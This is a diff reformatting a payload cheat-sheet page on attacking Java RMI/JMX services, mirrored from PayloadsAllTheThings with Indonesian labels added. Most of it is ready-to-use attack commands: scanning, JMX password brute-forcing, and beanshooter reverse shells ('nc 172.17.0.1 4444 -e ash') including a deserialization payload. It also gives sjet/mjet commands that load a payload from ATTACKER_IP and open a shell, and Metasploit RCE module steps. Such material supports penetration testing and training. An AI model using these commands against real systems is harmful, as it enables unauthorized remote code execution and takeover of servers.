@@ -1,93 +1,147 @@
 # Java RMI
 
-Source page: https://hexbrainai.com/payloads/Java%20RMI
+---
 
-## Overview
+> Kategori: **Runtime & File Handling** · Total Bab: **8** · Sumber: https://hexbrainai.com/payloads/Java%20RMI
+
+---
+
+## 1. Overview
 
 > Java RMI (Remote Method Invocation) is a Java API that allows an object running in one JVM (Java Virtual Machine) to invoke methods on an object running in another JVM, even if they're on different physical machines. RMI provides a mechanism for Java-based distributed computing.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#java-rmi
 
-## Tools
+---
 
-- siberas/sjet - siberas JMX exploitation toolkit
-- mogwailabs/mjet - MOGWAI LABS JMX exploitation toolkit
-- qtc-de/remote-method-guesser - Java RMI Vulnerability Scanner
-- qtc-de/beanshooter - JMX enumeration and attacking tool.
+## 2. Tools
 
-Sources:
+- [siberas/sjet](https://github.com/siberas/sjet) - siberas JMX exploitation toolkit
+- [mogwailabs/mjet](https://github.com/mogwailabs/mjet) - MOGWAI LABS JMX exploitation toolkit
+- [qtc-de/remote-method-guesser](https://github.com/qtc-de/remote-method-guesser) - Java RMI Vulnerability Scanner
+- [qtc-de/beanshooter](https://github.com/qtc-de/beanshooter) - JMX enumeration and attacking tool.
+
+**Referensi:**
 - https://github.com/siberas/sjet
 - https://github.com/mogwailabs/mjet
 - https://github.com/qtc-de/remote-method-guesser
 - https://github.com/qtc-de/beanshooter
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#tools
 
-## Detection
+---
 
-- Using nmap : powershell 10 lines Copy 1 2 3 4 5 6 7 8 9 10 $ nmap -sV --script "rmi-dumpregistry or rmi-vuln-classloader" -p TARGET_PORT TARGET_IP -Pn -v 1089/tcp open java-rmi Java RMI | rmi-vuln-classloader: | VULNERABLE: | RMI registry default configuration remote code execution vulnerability | State: VULNERABLE | Default configuration of RMI registry allows loading classes from remote URLs which can lead to remote code execution. | rmi-dumpregistry: | jmxrmi | javax.management.remote.rmi.RMIServerImpl_Stub
-- Using qtc-de/remote-method-guesser : shell 21 lines Copy 1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 19 20 21 $ rmg scan 172.17.0.2 --ports 0-65535 [+] Scanning 6225 Ports on 172.17.0.2 for RMI services. [+] [HIT] Found RMI service(s) on 172.17.0.2:40393 (DGC) [+] [HIT] Found RMI service(s) on 172.17.0.2:1090 (Registry, DGC) [+] [HIT] Found RMI service(s) on 172.17.0.2:9010 (Registry, Activator, DGC) [+] [6234 / 6234] [#############################] 100% [+] Portscan finished. $ rmg enum 172.17.0.2 9010 [+] RMI registry bound names: [+] [+] - plain-server2 [+] --> de.qtc.rmg.server.interfaces.IPlainServer (unknown class) [+] Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ff7, 9040809218460289711] [+] - legacy-service [+] --> de.qtc.rmg.server.legacy.LegacyServiceImpl_Stub (unknown class) [+] Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ffc, 4854919471498518309] [+] - plain-server [+] --> de.qtc.rmg.server.interfaces.IPlainServer (unknown class) [+] Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ff8, 6721714394791464813] [...]
-- Using rapid7/metasploit-framework shell 4 lines Copy 1 2 3 4 use auxiliary/scanner/misc/java_rmi_server set RHOSTS <IPs> set RPORT <PORT> run
+## 3. Detection
 
-Sources:
+- Using [nmap](https://nmap.org/):
+  ```powershell
+  $ nmap -sV --script "rmi-dumpregistry or rmi-vuln-classloader" -p TARGET_PORT TARGET_IP -Pn -v
+  1089/tcp open  java-rmi Java RMI
+  | rmi-vuln-classloader:
+  |   VULNERABLE:
+  |   RMI registry default configuration remote code execution vulnerability
+  |     State: VULNERABLE
+  |       Default configuration of RMI registry allows loading classes from remote URLs which can lead to remote code execution.
+  | rmi-dumpregistry:
+  |   jmxrmi
+  |     javax.management.remote.rmi.RMIServerImpl_Stub
+  ```
+- Using [qtc-de/remote-method-guesser](https://github.com/qtc-de/remote-method-guesser):
+  ```shell
+  $ rmg scan 172.17.0.2 --ports 0-65535
+  [+] Scanning 6225 Ports on 172.17.0.2 for RMI services.
+  [+]  [HIT] Found RMI service(s) on 172.17.0.2:40393 (DGC)
+  [+]  [HIT] Found RMI service(s) on 172.17.0.2:1090  (Registry, DGC)
+  [+]  [HIT] Found RMI service(s) on 172.17.0.2:9010  (Registry, Activator, DGC)
+  [+]  [6234 / 6234] [#############################] 100%
+  [+] Portscan finished.
+  
+  $ rmg enum 172.17.0.2 9010
+  [+] RMI registry bound names:
+  [+]
+  [+]  - plain-server2
+  [+]   --> de.qtc.rmg.server.interfaces.IPlainServer (unknown class)
+  [+]       Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ff7, 9040809218460289711]
+  [+]  - legacy-service
+  [+]   --> de.qtc.rmg.server.legacy.LegacyServiceImpl_Stub (unknown class)
+  [+]       Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ffc, 4854919471498518309]
+  [+]  - plain-server
+  [+]   --> de.qtc.rmg.server.interfaces.IPlainServer (unknown class)
+  [+]       Endpoint: iinsecure.dev:39153 ObjID: [-af587e6:17d6f7bb318:-7ff8, 6721714394791464813]
+  [...]
+  ```
+- Using [rapid7/metasploit-framework](https://github.com/rapid7/metasploit-framework)
+  ```shell
+  use auxiliary/scanner/misc/java_rmi_server
+  set RHOSTS <IPs>
+  set RPORT <PORT>
+  run
+  ```
+
+**Referensi:**
 - https://nmap.org/
 - https://github.com/qtc-de/remote-method-guesser
 - https://github.com/rapid7/metasploit-framework
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#detection
 
-## Methodology
+---
+
+## 4. Methodology
 
 If a Java Remote Method Invocation (RMI) service is poorly configured, it becomes vulnerable to various Remote Code Execution (RCE) methods. One method involves hosting an MLet file and directing the JMX service to load MBeans from a distant server, achievable using tools like mjet or sjet. The remote-method-guesser tool is newer and combines RMI service enumeration with an overview of recognized attack strategies.
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#methodology
 
-## Methodology > RCE using beanshooter
+---
 
-- List available attributes: beanshooter info 172.17.0.2 9010
-- Display value of an attribute: beanshooter attr 172.17.0.2 9010 java.lang:type=Memory Verbose
-- Set the value of an attribute: beanshooter attr 172.17.0.2 9010 java.lang:type=Memory Verbose true --type boolean
-- Bruteforce a password protected JMX service: beanshooter brute 172.17.0.2 1090
-- List registered MBeans: beanshooter list 172.17.0.2 9010
-- Deploy an MBean: beanshooter deploy 172.17.0.2 9010 non.existing.example.ExampleBean qtc.test:type=Example --jar-file exampleBean.jar --stager-url http://172.17.0.1:8000
-- Enumerate JMX endpoint: beanshooter enum 172.17.0.2 1090
-- Invoke method on a JMX endpoint: beanshooter invoke 172.17.0.2 1090 com.sun.management:type=DiagnosticCommand --signature 'vmVersion()'
-- Invoke arbitrary public and static Java methods: ps1 2 lines Copy 1 2 beanshooter model 172.17.0.2 9010 de.qtc.beanshooter:version=1 java.io.File 'new java.io.File("/")' beanshooter invoke 172.17.0.2 9010 de.qtc.beanshooter:version=1 --signature 'list()'
-- Standard MBean execution: beanshooter standard 172.17.0.2 9010 exec 'nc 172.17.0.1 4444 -e ash'
-- Deserialization attacks on a JMX endpoint: beanshooter serial 172.17.0.2 1090 CommonsCollections6 "nc 172.17.0.1 4444 -e ash" --username admin --password admin
+## 5. Methodology > RCE using beanshooter
 
-Sources:
+- List available attributes: `beanshooter info 172.17.0.2 9010`
+- Display value of an attribute: `beanshooter attr 172.17.0.2 9010 java.lang:type=Memory Verbose`
+- Set the value of an attribute: `beanshooter attr 172.17.0.2 9010 java.lang:type=Memory Verbose true --type boolean`
+- Bruteforce a password protected JMX service: `beanshooter brute 172.17.0.2 1090`
+- List registered MBeans: `beanshooter list 172.17.0.2 9010`
+- Deploy an MBean: `beanshooter deploy 172.17.0.2 9010 non.existing.example.ExampleBean qtc.test:type=Example --jar-file exampleBean.jar --stager-url http://172.17.0.1:8000`
+- Enumerate JMX endpoint: `beanshooter enum 172.17.0.2 1090`
+- Invoke method on a JMX endpoint: `beanshooter invoke 172.17.0.2 1090 com.sun.management:type=DiagnosticCommand --signature 'vmVersion()'`
+- Invoke arbitrary public and static Java methods:
+  ```shell
+  beanshooter model 172.17.0.2 9010 de.qtc.beanshooter:version=1 java.io.File 'new java.io.File("/")'
+  beanshooter invoke 172.17.0.2 9010 de.qtc.beanshooter:version=1 --signature 'list()'
+  ```
+- Standard MBean execution: `beanshooter standard 172.17.0.2 9010 exec 'nc 172.17.0.1 4444 -e ash'`
+- Deserialization attacks on a JMX endpoint: `beanshooter serial 172.17.0.2 1090 CommonsCollections6 "nc 172.17.0.1 4444 -e ash" --username admin --password admin`
+
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#rce-using-beanshooter
 
-## Methodology > RCE using sjet or mjet > Requirements
+---
+
+## 6. Methodology > RCE using sjet or mjet > Requirements
 
 - Jython
 - The JMX server can connect to a http service that is controlled by the attacker
 - JMX authentication is not enabled
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#requirements
 
-## Methodology > RCE using sjet or mjet > Remote Command Execution
+---
+
+## 7. Methodology > RCE using sjet or mjet > Remote Command Execution
 
 The attack involves the following steps:
 
 - Starting a web server that hosts the MLet and a JAR file with the malicious MBeans
-- Creating a instance of the MBean javax.management.loading.MLet on the target server, using JMX
-- Invoking the getMBeansFromURL method of the MBean instance, passing the webserver URL as parameter. The JMX service will connect to the http server and parse the MLet file.
+- Creating a instance of the MBean `javax.management.loading.MLet` on the target server, using JMX
+- Invoking the `getMBeansFromURL` method of the MBean instance, passing the webserver URL as parameter. The JMX service will connect to the http server and parse the MLet file.
 - The JMX service downloads and loades the JAR files that were referenced in the MLet file, making the malicious MBean available over JMX.
 - The attacker finally invokes methods from the malicious MBean.
 
-Exploit the JMX using
-siberas/sjet
-or
-mogwailabs/mjet
+Exploit the JMX using [siberas/sjet](https://github.com/siberas/sjet) or [mogwailabs/mjet](https://github.com/mogwailabs/mjet)
 
-powershell
-10 lines
-Copy
-
-```
+```powershell
 jython sjet.py TARGET_IP TARGET_PORT super_secret install http://ATTACKER_IP:8000 8000
 jython sjet.py TARGET_IP TARGET_PORT super_secret command "ls -la"
 jython sjet.py TARGET_IP TARGET_PORT super_secret shell
@@ -100,18 +154,16 @@ jython mjet.py TARGET_IP TARGET_PORT command super_secret "whoami"
 jython mjet.py TARGET_IP TARGET_PORT command super_secret shell
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/siberas/sjet
 - https://github.com/mogwailabs/mjet
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#remote-command-execution
 
-## Methodology > RCE using Metasploit
+---
 
-shell
-5 lines
-Copy
+## 8. Methodology > RCE using Metasploit
 
-```
+```shell
 use exploit/multi/misc/java_rmi_server
 set RHOSTS <IPs>
 set RPORT <PORT>
@@ -119,5 +171,5 @@ set RPORT <PORT>
 run
 ```
 
-Sources:
+**Referensi:**
 - https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Java%20RMI/README.md#rce-using-metasploit
